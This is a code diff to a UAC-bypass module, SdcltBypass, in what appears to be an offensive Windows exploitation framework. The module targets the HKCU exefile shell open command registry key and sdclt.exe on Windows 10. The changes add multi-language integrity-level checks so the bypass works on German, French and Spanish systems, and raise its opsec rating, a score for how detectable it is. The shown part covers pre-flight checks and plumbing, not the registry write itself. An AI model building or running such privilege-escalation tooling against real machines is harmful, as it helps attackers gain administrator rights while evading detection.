@@ -59,12 +59,33 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.locale import sanitize_command_arg
 
 # ---------------------------------------------------------------------------
 # Constants
 # ---------------------------------------------------------------------------
 
 _REG_KEY = r"HKCU\Software\Classes\exefile\Shell\Open\command"
+
+# Multi-locale integrity level patterns for whoami /groups output
+_HIGH_INTEGRITY = (
+    "high mandatory level",
+    "hohe verbindlichkeitsstufe",
+    "niveau obligatoire élevé",
+    "nivel obligatorio alto",
+)
+_MEDIUM_INTEGRITY = (
+    "medium mandatory level",
+    "mittlere verbindlichkeitsstufe",
+    "niveau obligatoire moyen",
+    "nivel obligatorio medio",
+)
+_SYSTEM_INTEGRITY = (
+    "system mandatory level",
+    "systemverbindlichkeitsstufe",
+    "niveau obligatoire système",
+    "nivel obligatorio del sistema",
+)
 
 
 class SdcltBypass(BaseModule):
@@ -91,7 +112,7 @@ class SdcltBypass(BaseModule):
     target_os = ["Windows 10"]
     required_privileges: list[str] = []
     required_access = RequiredAccess.LOCAL_SHELL
-    opsec_rating = OpsecRating.LOW
+    opsec_rating = OpsecRating.MEDIUM
     opsec_artifacts = [
         "Registry key creation under HKCU\\Software\\Classes\\exefile",
         "Process creation (sdclt.exe, payload)",
@@ -153,7 +174,7 @@ class SdcltBypass(BaseModule):
         output_lines.append("=" * 70)
         output_lines.append("")
 
-        command = self.get_option("COMMAND")
+        command = sanitize_command_arg(self.get_option("COMMAND"))
 
         try:
             # Pre-flight
@@ -278,12 +299,12 @@ class SdcltBypass(BaseModule):
 
         # Check 2: Integrity level
         lower = stdout.lower()
-        if "high mandatory level" in lower:
+        if any(kw in lower for kw in _HIGH_INTEGRITY):
             return False, "Already running with High integrity"
-        if "system mandatory level" in lower:
+        if any(kw in lower for kw in _SYSTEM_INTEGRITY):
             return False, "Already running as SYSTEM"
 
-        integrity = "Medium" if "medium mandatory level" in lower else "Unknown"
+        integrity = "Medium" if any(kw in lower for kw in _MEDIUM_INTEGRITY) else "Unknown"
 
         # Check 3: UAC consent level
         stdout, _, rc = await self._exec(
